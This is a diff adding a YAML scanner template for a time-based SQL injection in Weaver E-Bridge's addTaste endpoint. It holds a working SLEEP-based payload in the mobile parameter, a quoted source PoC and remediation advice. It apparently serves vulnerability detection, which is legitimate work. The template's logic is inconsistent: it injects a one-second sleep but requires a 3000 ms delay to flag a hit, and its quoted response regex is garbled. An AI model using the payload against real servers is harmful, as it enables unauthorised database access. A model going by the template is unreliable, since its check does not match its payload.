@@ -1,0 +1,73 @@
+Id:
+VulnIde: 'vuln-Tss-1097-2'
+Name: '泛微E-BridgeaddTasteSQL注入漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/taste/addTaste?company=111&userName=111&openid=111&source=111&mobile=111%27%20AND%20(SELECT%207604%20FROM%20(SELECT(1))ZQXL)--%20YAby'
+    Remark: '第一步（基线）：把延时/重负载表达式换成常量 1 的同一请求，实测正常耗时'
+  - Method: GET
+    Url: '/taste/addTaste?company=111&userName=111&openid=111&source=111&mobile=111%27%20AND%20(SELECT%207604%20FROM%20(SELECT(SLEEP(1)))ZQXL)--%20YAby'
+    Remark: '第二步（注入）：原始载荷（含延时/重负载表达式），耗时显著长于基线即判定'
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ''
+    BaselineIndex: 0
+    DeltaMs: 3000
+TestDepth: single-domain
+Verification: unverified
+Confidence: 55
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.1'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】泛微 E-Bridge addTaste SQL注入漏洞
+
+  漏洞说明
+
+  上海泛微网络科技股份有限公司云桥e-Bridge /addTaste 存在SQL注入漏洞，攻击者可利用该漏洞获取数据库敏感信息。
+
+  Fofa语法
+
+  暂无
+
+  漏洞POC
+
+  GET /taste/addTaste?company=111&userName=111&openid=111&source=111&mobile=111%27%20AND%20(SELECT%207604%20FROM%20(SELECT(SLEEP(1)))ZQXL)--%20YAby HTTP/1.1
+
+  响应代码特征
+
+  -1
+
+  响应内容特征
+
+  ^(?=.
+  ?FILTERED)(?=.
+  ?true).*?$
+
+  上传文件定位
+
+  暂无
+
+  更新: 2024-05-30 18:07:31
+
+  原文: 
+  https://www.yuque.com/hacktwo/dtdx2v/fgmoaks9m9curl41
+  【判定依据（耗时基线）】第二步带延时 payload（`SLEEP(1)`），耗时 ≥ 第一步基线耗时 + 3000ms 即判定。用同一次扫描里**未注入请求的实测耗时**作基线，自适应目标与网络（绝对阈值在慢网络必误报）。
+  【已知边界】目标侧缓存/限流/抖动会干扰；payload 的数据库方言需与目标一致。
+  【语料来源】xsssql（xsssql/aid-63136）
+Solution: |-
+  使用参数化查询/预编译语句；对输入做类型与白名单校验；数据库账户最小权限；对接口做频率限制与超时控制（降低重负载注入的影响）。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://www.yuque.com/hacktwo/dtdx2v/fgmoaks9m9curl41'
+PocType: yaml
+PocNum: 2
+Hash: ""
